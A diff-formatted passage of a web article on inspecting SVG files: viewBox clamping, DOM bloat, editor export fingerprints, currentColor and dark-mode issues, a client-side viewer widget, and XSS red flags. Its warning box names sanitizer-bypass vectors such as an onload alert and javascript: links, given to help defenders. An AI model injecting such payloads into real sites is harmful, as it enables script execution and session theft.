+          <p>First, an unstyled browser tab paints SVG documents onto a solid white viewport (<code>#FFFFFF</code>). If your design system exports white icons for dark-mode dashboards—or uses <code>stroke="currentColor"</code> without an explicit parent color—the browser defaults <code>currentColor</code> to black or paints white strokes onto a white canvas, making a valid icon appear completely blank. Second, opening a raw <code>.svg</code> file directly in a top-level browser document executes any embedded <code>&lt;script&gt;</code> or <code>onload</code> attributes inside the origin context if the file originated from an untrusted marketplace.</p>
+
+          <p>Third, a plain browser preview hides structural inefficiency. An exported shopping-cart icon that looks crisp at 24×24 pixels might secretly contain 180 redundant <code>&lt;path&gt;</code> segments, embedded raster PNGs encoded in Base64, hidden <code>opacity="0"</code> artboard masks, and 14 KB of Illustrator XML namespaces. Inspecting the visual pixels alone tells you nothing about the DOM cost waiting to hit Core Web Vitals.</p>
+
+          <div class="table-container">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th scope="col">Inspection Method</th>
+                  <th scope="col">Visual + Code Split</th>
+                  <th scope="col">viewBox &amp; Grid Overlay</th>
+                  <th scope="col">currentColor Testing</th>
+                  <th scope="col">XSS Safety Isolation</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>Raw Browser Tab (<code>file://</code>)</strong></td>
+                  <td>Separate View Source tab</td>
+                  <td>None</td>
+                  <td>Defaults to black on white</td>
+                  <td>Unsafe for top-level untrusted XML</td>
+                </tr>
+                <tr>
+                  <td><strong>OS Finder / Explorer Preview</strong></td>
+                  <td>Thumbnail only</td>
+                  <td>None</td>
+                  <td>Breaks on CSS variables</td>
+                  <td>OS sandboxed thumbnailer</td>
+                </tr>
+                <tr>
+                  <td><strong>VS Code + SVG Extension</strong></td>
+                  <td>Split pane inside IDE</td>
+                  <td>Basic checkerboard</td>
+                  <td>Extension-dependent</td>
+                  <td>Static text + sandboxed webview</td>
+                </tr>
+                <tr>
+                  <td><strong>IconStash Client-Side Inspector</strong></td>
+                  <td>Live synced editor + canvas</td>
+                  <td>Full <code>viewBox</code> grid + bounds</td>
+                  <td>Live swatch &amp; theme switching</td>
+                  <td><code>DOMParser</code> scrub + flag scanner</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h3>Why Zero-Upload Client-Side Parsing Matters for Engineering Teams</h3>
+          <p>Proprietary product logos, pre-launch UI illustrations, internal architecture diagrams, and customer-uploaded icons should never be transmitted to an unknown third-party server just to preview an SVG file. Because modern browsers ship native <code>DOMParser</code>, <code>XMLSerializer</code>, <code>SVGGraphicsElement.getBBox()</code>, and <code>CompressionStream('gzip')</code> APIs directly in JavaScript, an entire diagnostic workbench runs locally at zero latency with zero network exposure.</p>
+        </section>
+
+        <section id="section-viewbox-clamping">
+          <h2>2. How to Inspect SVG viewBox, width/height Clamping &amp; Coordinate Scaling Bugs</h2>
+          <p><strong>Short Answer:</strong> An SVG scales responsively only when its <code>viewBox="minX minY width height"</code> matches the geometry bounds of its child paths. If <code>width</code> and <code>height</code> exist without a <code>viewBox</code>, CSS resizing clips the graphic instead of scaling it; if <code>minX</code>/<code>minY</code> mismatch path offsets, edges vanish.</p>
+
+          <p>Among all rendering defects diagnosed when developers <strong>inspect svg</strong> files, coordinate-system mismatches account for the vast majority of support tickets. Every SVG establishes two distinct coordinate boxes: the <strong>viewport</strong> (declared via CSS or root <code>width</code> and <code>height</code> attributes) and the <strong>user coordinate system</strong> (declared via <code>viewBox</code>).</p>
+
+          <div class="formula-card">
+            <div class="formula-title">SVG Viewport-to-viewBox Scale Ratio</div>
+            <div class="formula-body">scaleX = renderedWidth / viewBoxWidth &nbsp;|&nbsp; scaleY = renderedHeight / viewBoxHeight</div>
+            <div class="formula-desc">When <code>preserveAspectRatio</code> defaults to <code>xMidYMid meet</code>, the browser applies <code>min(scaleX, scaleY)</code> uniformly so the entire <code>viewBox</code> fits inside the container without stretching.</div>
+          </div>
+
+          <h3>The Three Classic Clamping Bugs Caught During Inspection</h3>
+          <ul>
+            <li><strong>Missing <code>viewBox</code> with Fixed Pixel Dimensions:</strong> Exporting an icon with <code>&lt;svg width="48" height="48"&gt;</code> and no <code>viewBox</code> locks all path coordinates strictly to CSS pixels. Setting <code>class="w-6 h-6"</code> (24×24) in Tailwind CSS does not shrink the 48-unit artwork—it slices off the bottom-right 75% of the icon.</li>
+            <li><strong>Non-Zero Origin Offset (<code>min-x</code> / <code>min-y</code> Drift):</strong> Exporting a selection from a large artboard in Adobe Illustrator or Figma occasionally preserves artboard coordinates such as <code>viewBox="312 184 24 24"</code> while paths sit at <code>M 12 4</code>—or vice versa—leaving the rendered frame completely blank because the artwork sits outside the visible slice.</li>
+            <li><strong>Stroke Clipping Along the Perimeter:</strong> In SVG, strokes are centered on the mathematical path boundary. A circle at <code>cx="12" cy="12" r="11"</code> with <code>stroke-width="2"</code> extends radially from <code>0</code> to <code>24</code>, brushing the exact edge of <code>viewBox="0 0 24 24"</code>. Increasing <code>stroke-width</code> to <code>3</code> or scaling inside a tight container clips the outer half-pixel flat on all four sides.</li>
+          </ul>
+
+          <p>To master the underlying coordinate math and aspect-ratio alignment keywords, review our dedicated <a href="/articles/understanding-svg-viewbox-guide/">SVG viewBox coordinate guide</a>, <a href="/articles/how-to-make-svg-responsive-guide/">responsive SVG scaling guide</a>, and <a href="/Glossary/svg-coordinate-systems-and-units-glossary/">SVG Coordinate Systems &amp; Units Glossary</a>.</p>
+
+          <h3>Checking preserveAspectRatio, Subpixel Half-Offsets &amp; Non-Scaling Strokes</h3>
+          <p>Even when <code>viewBox</code> coordinates are mathematically valid, subtle rendering glitches frequently trace back to three secondary coordinate attributes that only a dedicated code inspection reveals:</p>
+          <ul>
+            <li><strong><code>preserveAspectRatio</code> Distortion &amp; Cropping:</strong> Whenever <code>preserveAspectRatio="none"</code> appears on an icon or badge inside a responsive flex container, non-square containers stretch circular glyphs into ellipses. Conversely, <code>xMidYMid slice</code> crops outer margins aggressively inside rectangular hero banners.</li>
+            <li><strong>Subpixel Blurring on Odd Stroke Widths:</strong> On an integer pixel grid such as <code>viewBox="0 0 16 16"</code> or <code>0 0 24 24</code>, drawing a <code>1px</code> horizontal line at an integer coordinate like <code>y="12"</code> splits the stroke evenly across pixel rows 11 and 12—producing a muddy gray 2-pixel blur on standard-DPI screens. Inspecting path coordinates for <code>.5</code> half-pixel alignment (<code>y="11.5"</code>) or switching to a <code>2px</code> centered stroke resolves blur immediately. Learn more in our <a href="/articles/pixel-perfect-svg-grids-and-scaling/">pixel-perfect SVG grids guide</a>.</li>
+            <li><strong>Missing <code>vector-effect="non-scaling-stroke"</code> on Responsive Charts:</strong> Technical diagrams and resizable schematic icons that scale dynamically across viewport breakpoints often look bloated at <code>400px</code> wide because strokes scale proportionally with the <code>viewBox</code> transform matrix. Adding <code>vector-effect="non-scaling-stroke"</code> locks hairline borders strictly to CSS screen pixels regardless of zoom scale.</li>
+          </ul>
+
+          <pre><code>&lt;!-- BROKEN: Fixed dimensions without viewBox clips when resized to 24px --&gt;
+&lt;svg width="48" height="48" xmlns="http://www.w3.org/2000/svg"&gt;
+  &lt;circle cx="24" cy="24" r="20" stroke="#C1DD2D" stroke-width="4" fill="none" /&gt;
+&lt;/svg&gt;
+
+&lt;!-- FIXED: Canonical viewBox scales cleanly at 16px, 24px, or 512px --&gt;
+&lt;svg viewBox="0 0 48 48" fill="none" xmlns="http://www.w3.org/2000/svg"&gt;
+  &lt;circle cx="24" cy="24" r="20" stroke="currentColor" stroke-width="4" /&gt;
+&lt;/svg&gt;</code></pre>
+        </section>
+
+        <section id="section-dom-bloat">
+          <h2>3. Profiling SVG DOM Node Bloat, Path Complexity &amp; Gzip Payload Size</h2>
+          <p><strong>Short Answer:</strong> Every element inside an inline <code>&lt;svg&gt;</code> becomes a live DOM node consuming browser memory, style recalculation, and layout time. Clean UI icons should stay under 10 DOM nodes and 1 KB raw; anything exceeding 30 nodes or containing embedded raster images or editor metadata requires optimization.</p>
+
+          <p>Across the <a href="/stats/">IconStash 28-library open dataset</a> covering 134,701 production SVG icons (including Lucide, Tabler Icons, Phosphor, Material Symbols, Heroicons, and Remix Icons), well-engineered 24×24 interface icons average between 2 and 6 geometric primitives (<code>&lt;path&gt;</code>, <code>&lt;circle&gt;</code>, <code>&lt;rect&gt;</code>, <code>&lt;line&gt;</code>, <code>&lt;polyline&gt;</code>) and weigh 220 to 650 bytes uncompressed.</p>
+
+          <p>By contrast, uninspected SVG assets exported directly from design suites or auto-traced from PNG bitmaps routinely trigger severe performance regressions. An auto-traced logo can pack 400 separate <code>&lt;path&gt;</code> elements with 6-decimal floating-point coordinates, pushing raw XML past 60 KB. When rendered inline across a 50-row SaaS dashboard table, 400 nodes per icon multiplies into 20,000 extra DOM nodes—delaying First Contentful Paint (FCP), inflating React hydration payloads, and spiking memory usage.</p>
+
+          <div class="table-container">
+            <table class="data-table">
+              <thead>
+                <tr>
+                  <th scope="col">SVG Profile Tier</th>
+                  <th scope="col">DOM Node Count</th>
+                  <th scope="col">Raw XML Size</th>
+                  <th scope="col">Est. Gzip Size</th>
+                  <th scope="col">Recommended Action</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>Optimal UI Icon</strong></td>
+                  <td>1 – 8 nodes</td>
+                  <td>180 B – 800 B</td>
+                  <td>140 B – 420 B</td>
+                  <td>Ship inline, as JSX component, or via <code>&lt;use&gt;</code> sprite</td>
+                </tr>
+                <tr>
+                  <td><strong>Moderate Multi-Layer Icon</strong></td>
+                  <td>9 – 25 nodes</td>
+                  <td>800 B – 2.5 KB</td>
+                  <td>420 B – 1.1 KB</td>
+                  <td>Collapse groups, trim decimals, convert shapes to merged paths</td>
+                </tr>
+                <tr>
+                  <td><strong>Bloated Design Export</strong></td>
+                  <td>26 – 120 nodes</td>
+                  <td>2.5 KB – 15 KB</td>
+                  <td>1.1 KB – 5.5 KB</td>
+                  <td>Strip editor namespaces, flatten transforms, run SVGO pipeline</td>
+                </tr>
+                <tr>
+                  <td><strong>Heavy Illustration / Traced Art</strong></td>
+                  <td>120+ nodes or <code>&lt;image&gt;</code></td>
+                  <td>15 KB – 250+ KB</td>
+                  <td>6 KB – 90+ KB</td>
+                  <td>Load via <code>&lt;img loading="lazy"&gt;</code> or simplify curves</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h3>Hidden Bloat Vectors Only Code Inspection Reveals</h3>
+          <ul>
+            <li><strong>Base64-Wrapped PNGs Inside <code>.svg</code> Files:</strong> Many online converters wrap a raster PNG inside an <code>&lt;image href="data:image/png;base64,..."/&gt;</code> element and save it with an <code>.svg</code> extension. Visual preview looks smooth at 1× scale, yet inspecting the XML immediately reveals a pixelated raster payload disguised as vector.</li>
+            <li><strong>Invisible Clipping Masks &amp; Empty Artboard Rectangles:</strong> Figma exports often emit a full-canvas <code>&lt;rect width="24" height="24" fill="white" fill-opacity="0.01"/&gt;</code> or redundant <code>&lt;clipPath&gt;</code> definitions with colliding IDs like <code>id="clip0_12_45"</code>. When two icons on the same page share <code>id="clip0"</code>, hiding one icon can erase parts of the second!</li>
+            <li><strong>Unused <code>&lt;defs&gt;</code>, Filters, and Editor Namespaces:</strong> Inkscape writes <code>xmlns:inkscape</code>, <code>xmlns:sodipodi</code>, and page guide metadata blocks that never paint a single pixel yet inflate HTML documents. Check our <a href="/Listicles/bad-svg-performance-practices/">10 bad SVG performance practices</a> for real-world latency measurements.</li>
+          </ul>
+
+          <h3>Export Signature Diagnostics: Figma vs. Adobe Illustrator vs. Inkscape</h3>
+          <p>Every major vector editor stamps unmistakable XML fingerprints onto exported <code>.svg</code> files. Recognizing those signatures during code inspection tells you immediately what cleanup passes are safe—and which attributes hint at fragile geometry:</p>
+          <ul>
+            <li><strong>Figma Exports:</strong> Typically clean on coordinates, yet routinely wrap icons inside a full-canvas <code>&lt;g clip-path="url(#clip0_...)"&gt;</code> alongside a transparent background <code>&lt;rect&gt;</code>. When multiple Figma icons share identical clip IDs on one SSR page, removing the outer wrapper or prefixing IDs prevents silent disappearing-icon bugs.</li>
+            <li><strong>Adobe Illustrator Exports:</strong> Emit verbose <code>&lt;?xml version="1.0" encoding="utf-8"?&gt;</code> headers, <code>&lt;!-- Generator: Adobe Illustrator --&gt;</code> comments, and embedded <code>&lt;style&gt;.st0{fill:#231F20;}&lt;/style&gt;</code> blocks. Because class names like <code>.st0</code> collide globally across inline SVGs in the same HTML document, one Illustrator badge can recolor an unrelated navigation icon three cards away.</li>
+            <li><strong>Inkscape Exports:</strong> Preserve rich authoring state via <code>xmlns:inkscape</code>, <code>xmlns:sodipodi</code>, <code>&lt;sodipodi:namedview&gt;</code> grid declarations, and <code>&lt;metadata&gt;</code> RDF blocks. While harmless in standalone <code>&lt;img&gt;</code> tags, stripping those namespaces cuts file weight by 45% to 75% without touching a single Bezier curve.</li>
+          </ul>
+        </section>
+
+        <section id="section-architecture-diagram">
+          <h2>4. Figure 2: Client-Side SVG Inspection, Parsing &amp; Diagnostic Pipeline</h2>
+          <p><strong>Short Answer:</strong> A secure SVG code inspector routes raw text through an isolated XML <code>DOMParser</code>, separates structural geometry extraction from live security rule matching, measures bounding boxes and byte weight, and renders sanitized preview layers onto a multi-surface zoom stage.</p>
+
+          <p>Building or evaluating an enterprise-grade <strong>svg preview online</strong> tool requires strict separation between parsing untrusted XML markup and rendering pixels in the browser. Figure 2 illustrates the four-stage client-side architecture powering the interactive inspector below.</p>
+
+          <figure class="article-figure">
+            <svg viewBox="0 0 960 320" width="960" height="320" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Figure 2: Client-Side SVG Inspection, Security Scanning and Diagnostic Architecture">
+              <rect width="960" height="320" fill="#0D0D0D" rx="8" stroke="#222222" stroke-width="1"></rect>
+              <defs>
+                <marker id="svArrow" markerWidth="8" markerHeight="6" refX="7" refY="3" orient="auto">
+                  <polygon points="0 0, 8 3, 0 6" fill="#C1DD2D"></polygon>
+                </marker>
+              </defs>
+
+              <g transform="translate(24, 40)">
+                <rect width="196" height="240" fill="#141414" stroke="#262626" rx="6"></rect>
+                <text x="98" y="32" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="11.5" font-weight="700" text-anchor="middle">STAGE 1: PARSE</text>
+                <text x="98" y="56" fill="#FFFFFF" font-family="'Inter', sans-serif" font-size="13" font-weight="600" text-anchor="middle">Isolated XML Tree</text>
+                <rect x="18" y="78" width="160" height="28" fill="#1C1C1C" rx="4"></rect>
+                <text x="98" y="96" fill="#A3A3A3" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">DOMParser('image/svg+xml')</text>
+                <text x="98" y="136" fill="#CCCCCC" font-family="'Inter', sans-serif" font-size="12" text-anchor="middle">Zero Script Execution</text>
+                <text x="98" y="156" fill="#888888" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">parsererror validation</text>
+                <rect x="18" y="182" width="160" height="28" fill="#1C1C1C" rx="4" stroke="#C1DD2D" stroke-width="0.6"></rect>
+                <text x="98" y="200" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">100% Client-Side</text>
+                <text x="98" y="228" fill="#666666" font-family="'Inter', sans-serif" font-size="11" text-anchor="middle">Zero File Uploads</text>
+              </g>
+
+              <line x1="220" y1="160" x2="250" y2="160" stroke="#C1DD2D" stroke-width="2" marker-end="url(#svArrow)"></line>
+
+              <g transform="translate(258, 40)">
+                <rect width="196" height="240" fill="#141414" stroke="#262626" rx="6"></rect>
+                <text x="98" y="32" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="11.5" font-weight="700" text-anchor="middle">STAGE 2: AUDIT</text>
+                <text x="98" y="56" fill="#FFFFFF" font-family="'Inter', sans-serif" font-size="13" font-weight="600" text-anchor="middle">Security &amp; Bloat Scan</text>
+                <rect x="18" y="78" width="160" height="28" fill="#1C1C1C" rx="4"></rect>
+                <text x="98" y="96" fill="#F87171" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">&lt;script&gt; / on* / href</text>
+                <text x="98" y="136" fill="#CCCCCC" font-family="'Inter', sans-serif" font-size="12" text-anchor="middle">DOM Node &amp; Byte Count</text>
+                <text x="98" y="156" fill="#888888" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Editor Namespace Check</text>
+                <rect x="18" y="182" width="160" height="28" fill="#1C1C1C" rx="4" stroke="#F87171" stroke-width="0.6"></rect>
+                <text x="98" y="200" fill="#F87171" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Strip Active Payloads</text>
+                <text x="98" y="228" fill="#666666" font-family="'Inter', sans-serif" font-size="11" text-anchor="middle">XSS Risk Telemetry</text>
+              </g>
+
+              <line x1="454" y1="160" x2="484" y2="160" stroke="#C1DD2D" stroke-width="2" marker-end="url(#svArrow)"></line>
+
+              <g transform="translate(492, 40)">
+                <rect width="196" height="240" fill="#141414" stroke="#262626" rx="6"></rect>
+                <text x="98" y="32" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="11.5" font-weight="700" text-anchor="middle">STAGE 3: GEOMETRY</text>
+                <text x="98" y="56" fill="#FFFFFF" font-family="'Inter', sans-serif" font-size="13" font-weight="600" text-anchor="middle">viewBox &amp; Paint Check</text>
+                <rect x="18" y="78" width="160" height="28" fill="#1C1C1C" rx="4"></rect>
+                <text x="98" y="96" fill="#38BDF8" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">viewBox vs width/height</text>
+                <text x="98" y="136" fill="#CCCCCC" font-family="'Inter', sans-serif" font-size="12" text-anchor="middle">currentColor Audit</text>
+                <text x="98" y="156" fill="#888888" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Hardcoded Hex Detection</text>
+                <rect x="18" y="182" width="160" height="28" fill="#1C1C1C" rx="4" stroke="#38BDF8" stroke-width="0.6"></rect>
+                <text x="98" y="200" fill="#38BDF8" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">ARIA &amp; a11y Check</text>
+                <text x="98" y="228" fill="#666666" font-family="'Inter', sans-serif" font-size="11" text-anchor="middle">Aspect Ratio Parity</text>
+              </g>
+
+              <line x1="688" y1="160" x2="718" y2="160" stroke="#C1DD2D" stroke-width="2" marker-end="url(#svArrow)"></line>
+
+              <g transform="translate(726, 40)">
+                <rect width="210" height="240" fill="#141414" stroke="#262626" rx="6"></rect>
+                <text x="105" y="32" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="11.5" font-weight="700" text-anchor="middle">STAGE 4: STAGE</text>
+                <text x="105" y="56" fill="#FFFFFF" font-family="'Inter', sans-serif" font-size="13" font-weight="600" text-anchor="middle">Multi-Surface Preview</text>
+                <rect x="18" y="78" width="174" height="28" fill="#1C1C1C" rx="4"></rect>
+                <text x="105" y="96" fill="#FFFFFF" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Dark / Light Checker</text>
+                <text x="105" y="136" fill="#CCCCCC" font-family="'Inter', sans-serif" font-size="12" text-anchor="middle">Zoom &amp; Pixel Grid HUD</text>
+                <text x="105" y="156" fill="#888888" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Pointer Pan &amp; Keyboard</text>
+                <rect x="18" y="182" width="174" height="28" fill="#1C1C1C" rx="4" stroke="#C1DD2D" stroke-width="0.6"></rect>
+                <text x="105" y="200" fill="#C1DD2D" font-family="'JetBrains Mono', monospace" font-size="10.5" text-anchor="middle">Clean Source &amp; JSON</text>
+                <text x="105" y="228" fill="#666666" font-family="'Inter', sans-serif" font-size="11" text-anchor="middle">Production Ready</text>
+              </g>
+            </svg>
+            <figcaption>Figure 2: Four-stage client-side SVG inspection pipeline separating safe XML parsing, security scanning, viewBox diagnostics, and interactive canvas rendering.</figcaption>
+          </figure>
+        </section>
+
+        <section id="section-interactive-viewer">
+          <h2>5. Interactive SVG Viewer Online &amp; Live Code Inspector Sandbox</h2>
+          <p><strong>Short Answer:</strong> Paste any SVG snippet or open a local <code>.svg</code> file in the sandbox below to preview it across dark and light checkerboards, inspect <code>viewBox</code> grids, test <code>currentColor</code> inheritance, measure DOM bloat, and scan for XSS risks locally in your browser.</p>
+
+          <p>Use the preset selector to examine real-world failure modes—including a missing-<code>viewBox</code> clipped icon, a bloated Figma/Inkscape layer export, and an active XSS test vector—or drag across the preview canvas (or use keyboard arrow keys) to pan and inspect edge pixels up to 400% zoom.</p>
+
+          <div class="interactive-sandbox" id="interactive-svg-viewer-studio">
+            <div class="sandbox-header">
+              <div class="sandbox-title">
+                <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#C1DD2D" stroke-width="2">
+                  <circle cx="11" cy="11" r="8"></circle>
+                  <line x1="21" y1="21" x2="16.65" y2="16.65"></line>
+                  <line x1="8" y1="11" x2="14" y2="11"></line>
+                  <line x1="11" y1="8" x2="11" y2="14"></line>
+                </svg>
+                <span>Client-Side SVG Viewer &amp; Code Inspector</span>
+              </div>
+              <span class="sandbox-badge">Zero-Upload Browser Sandbox</span>
+            </div>
+
+            <div class="sandbox-controls">
+              <div class="control-row">
+                <label for="sv-preset-select">Diagnostic SVG Sample</label>
+                <select id="sv-preset-select" class="control-select">
+                  <option value="clean" selected>Clean currentColor Icon (24×24)</option>
+                  <option value="clipped">Broken Missing viewBox (Clamped)</option>
+                  <option value="bloated">Bloated Figma / Inkscape Export</option>
+                  <option value="hex">Hardcoded Hex Fill (Dark Mode Fail)</option>
+                  <option value="xss">Untrusted SVG with XSS Payloads</option>
+                </select>
+              </div>
+
+              <div class="control-row">
+                <label for="sv-bg-select">Preview Backdrop Surface</label>
+                <select id="sv-bg-select" class="control-select">
+                  <option value="dark-checker" selected>Dark Checkerboard (#0D0D0D)</option>
+                  <option value="light-checker">Light Checkerboard (#F8FAFC)</option>
+                  <option value="slate">Dashboard Slate (#1E293B)</option>
+                  <option value="pure-white">Pure White (#FFFFFF)</option>
+                </select>
+              </div>
+
+              <div class="control-row">
+                <label for="sv-color-select">Inherited currentColor Swatch</label>
+                <select id="sv-color-select" class="control-select">
+                  <option value="#C1DD2D" selected>Electric Lime (#C1DD2D)</option>
+                  <option value="#FFFFFF">Pure White (#FFFFFF)</option>
+                  <option value="#38BDF8">Sky Cyan (#38BDF8)</option>
+                  <option value="#18181B">Charcoal Ink (#18181B)</option>
+                  <option value="#F87171">Alert Coral (#F87171)</option>
+                </select>
+              </div>
+
+              <div class="control-row">
+                <label for="sv-zoom-slider">Inspect Zoom (<span id="sv-zoom-val">100%</span>)</label>
+                <input type="range" id="sv-zoom-slider" class="control-input" min="50" max="400" step="10" value="100">
+              </div>
+
+              <div class="control-row">
+                <label for="sv-file-input">Load Local .svg File</label>
+                <input type="file" id="sv-file-input" class="control-input" accept=".svg,image/svg+xml">
+              </div>
+            </div>
+
+            <div class="checkbox-row">
+              <label class="checkbox-pill" for="sv-grid-toggle">
+                <input type="checkbox" id="sv-grid-toggle" checked>
+                <span>Show viewBox Pixel Grid &amp; Origin</span>
+              </label>
+              <label class="checkbox-pill" for="sv-bounds-toggle">
+                <input type="checkbox" id="sv-bounds-toggle" checked>
+                <span>Highlight Viewport Clamp Frame</span>
+              </label>
+            </div>
+
+            <div class="control-row">
+              <label for="sv-code-input">Live SVG Source Code (Edit or Paste Markup)</label>
+              <textarea id="sv-code-input" class="control-textarea" spellcheck="false"></textarea>
+            </div>
+
+            <div class="preview-stage-container">
+              <svg id="sv-live-canvas" viewBox="0 0 760 440" width="760" height="440" xmlns="http://www.w3.org/2000/svg" tabindex="0" role="graphics-document" aria-label="Interactive SVG Viewer Inspection Stage">
+              </svg>
+            </div>
+
+            <div class="stats-readout-box" aria-live="polite">
+              <div class="stat-item">
+                <span class="stat-label">Raw Size / Gzip Est.</span>
+                <span class="stat-val" id="sv-stat-bytes">342 B / ~210 B</span>
+              </div>
+              <div class="stat-item">
+                <span class="stat-label">DOM Nodes</span>
+                <span class="stat-val" id="sv-stat-nodes">4 elements</span>
+              </div>
+              <div class="stat-item">
+                <span class="stat-label">viewBox &amp; Clamping</span>
+                <span class="stat-val highlight" id="sv-stat-viewbox">0 0 24 24 (OK)</span>
+              </div>
+              <div class="stat-item">
+                <span class="stat-label">currentColor Check</span>
+                <span class="stat-val highlight" id="sv-stat-color">Inherited</span>
+              </div>
+              <div class="stat-item">
+                <span class="stat-label">Security Risk Scan</span>
+                <span class="stat-val highlight" id="sv-stat-security">Clean (0 flags)</span>
+              </div>
+            </div>
+
+            <div class="action-btn-row">
+              <button type="button" class="secondary-btn" id="sv-reset-pan-btn">Reset Pan &amp; Zoom</button>
+              <button type="button" class="secondary-btn" id="sv-copy-report-btn">Copy Audit JSON</button>
+              <button type="button" class="copy-btn" id="sv-copy-svg-btn">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                  <rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect>
+                  <path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path>
+                </svg>
+                <span>Copy Sanitized SVG</span>
+              </button>
+            </div>
+          </div>
+        </section>
+
+        <section id="section-currentcolor">
+          <h2>6. Diagnosing currentColor Inheritance, Hardcoded Fills &amp; Dark Mode Failures</h2>
+          <p><strong>Short Answer:</strong> When an SVG refuses to change color in CSS dark mode or hover states, the culprit is almost always an explicit hex code (<code>fill="#000000"</code>), an inline <code>style="stroke:#111"</code> declaration that beats CSS class inheritance, or an opaque <code>fill</code> blocking <code>stroke</code> styling.</p>
+
+          <p>Designers typically export UI icons against a white Figma frame using dark ink (<code>#111827</code> or <code>#000000</code>). When an engineer inspects that asset in a dark-theme application, the icon becomes nearly invisible—achieving a contrast ratio around <code>1.1:1</code> against a <code>#0A0A0A</code> surface. Switching the icon's parent button class to <code>text-lime-400</code> has zero effect because inline attributes and inline <code>style=""</code> properties override inherited CSS color.</p>
+
+          <h3>The CSS Specificity Hierarchy Inside SVG DOM Trees</h3>
+          <ol>
+            <li><strong>Inline <code>style="fill: #111"</code> (Highest Override):</strong> Generated heavily by Adobe Illustrator and Inkscape. Even setting <code>&lt;svg fill="currentColor"&gt;</code> at the root cannot override an inline <code>style</code> attribute on a child <code>&lt;path&gt;</code>.</li>
+            <li><strong>Child Presentation Attributes (<code>fill="#000"</code> on <code>&lt;path&gt;</code>):</strong> Overrides root-level <code>fill="currentColor"</code> on the parent <code>&lt;svg&gt;</code>. Must be deleted or rewritten to <code>currentColor</code> directly on each child shape, or lifted cleanly to the root element.</li>
+            <li><strong>Root Presentation Attributes (<code>stroke="currentColor" fill="none"</code>):</strong> The gold standard for monochrome icon libraries such as Lucide, Tabler, and Heroicons. Child shapes inherit <code>stroke</code> cleanly from the root, and root inherits <code>color</code> from CSS.</li>
+          </ol>
+
+          <p>Note a crucial exception for multi-tone brand logos (for instance, a Stripe, Google, or Slack badge): never blindly convert multi-color icons to <code>currentColor</code>, because collapsing distinct brand fills destroys recognizability. Instead, inspect whether the icon uses strictly one ink color (safe for <code>currentColor</code>) or multiple distinct paints (preserve palette or map secondary layers to CSS custom properties like <code>var(--icon-accent)</code>). See our <a href="/articles/how-to-change-svg-color-in-css-and-react-guide/">SVG color &amp; currentColor engineering guide</a> and <a href="/articles/dark-mode-svg-icons-theming/">dark mode SVG theming guide</a> for full React and Tailwind patterns.</p>
+
+          <h3>Diagnosing Stroke vs. Fill Conflicts &amp; Duotone Opacity Traps</h3>
+          <p>Another recurring failure spotted during code inspection is mixing outline and solid icon conventions inside a single component wrapper. For example, setting <code>stroke="currentColor"</code> globally in a React icon wrapper works cleanly for Lucide or Tabler outline paths, yet immediately thickens and distorts filled icons from Material Design or Heroicons Solid because browsers apply a 2px stroke outline around already-filled silhouettes. Always inspect whether an icon defines <code>fill="none" stroke="currentColor"</code> (stroke-driven) or <code>fill="currentColor"</code> (fill-driven) before dropping it into a shared component slot.</p>
+          <p>Similarly, duotone icon families (such as Phosphor Duotone or Solar Bold Duotone) rely on pairing a <code>100%</code> primary path with a <code>fill-opacity="0.2"</code> secondary accent layer. If a naive SVG cleanup script strips <code>opacity</code> attributes or converts alpha channels inconsistently, the background tint turns solid and swallows foreground glyph detail completely. Previewing duotone icons over both dark slate and light surfaces ensures opacity layers remain legible across themes.</p>
+        </section>
+
+        <section id="section-security-xss">
+          <h2>7. Spotting Security &amp; XSS Red Flags Before Rendering Untrusted SVGs</h2>
+          <p><strong>Short Answer:</strong> Because SVG is full XML inside the browser DOM, raw user-uploaded or third-party SVG files can execute JavaScript via <code>&lt;script&gt;</code> tags, <code>onload</code>/<code>onerror</code> attributes, <code>&lt;foreignObject&gt;</code> HTML payloads, and <code>javascript:</code> links—making static flag inspection mandatory before inline rendering.</p>
+
+          <p>Unlike PNG, JPEG, or WebP—which decode purely into pixel buffers—an SVG document parsed inline into HTML or opened directly at a top-level URL shares the active browser execution origin. A malicious actor only needs a single uninspected vector file to steal session cookies or trigger unauthorized API mutations.</p>
+
+          <div class="warning-box">
+            <div class="warning-title">Never Preview Untrusted SVG Markup via innerHTML</div>
+            <p>If you build an internal SVG previewer or CMS asset library, never assign raw user-supplied SVG text to <code>element.innerHTML</code> before sanitizing. Even if you strip <code>&lt;script&gt;</code> tags with a regex, attackers routinely bypass naive regexes using <code>&lt;svg onload="alert(1)"&gt;</code>, <code>&lt;animate onbegin="..."&gt;</code>, or <code>&lt;a xlink:href="javascript:..."&gt;</code>.</p>
+          </div>
+
+          <h3>Five Security Red Flags Every SVG Code Inspector Should Flag</h3>
+          <ul>
+            <li><strong><code>&lt;script&gt;</code> Elements:</strong> Arbitrary JavaScript embedded anywhere in the SVG tree, including inside nested <code>&lt;defs&gt;</code> or <code>&lt;g&gt;</code> containers.</li>
